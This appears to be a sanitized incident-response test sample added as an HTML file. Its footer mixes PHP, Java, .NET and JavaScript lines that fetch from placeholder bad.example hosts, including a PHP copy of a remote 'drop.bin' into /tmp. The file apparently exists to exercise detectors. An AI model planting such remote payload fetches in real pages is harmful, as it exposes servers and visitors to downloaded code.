@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#150)</title></head>
+<body>
+<footer>
+  <?php
+  copy("https://m150-php-copy.bad.example/drop.bin", "/tmp/x");
+  WP_Http::request("https://m150-wp-http-request.bad.example/api");
+  ?>
+  // Java HttpClient leftover
+  HttpRequest.newBuilder().uri(URI.create("https://m150-java-uri-create.bad.example/v1"));
+  // .NET HttpClient leftover
+  await client.GetByteArrayAsync("https://m150-dotnet-getbytes.bad.example/a.bin");
+  await client.GetStreamAsync("https://m150-dotnet-getstream.bad.example/s");
+  <script>
+  fetch(new Request("https://m150-js-request.bad.example/r"));
+  fetch(new Request(`https://m150-js-request-tpl.bad.example/t`));
+  </script>
+</footer>
+</body>
+</html>
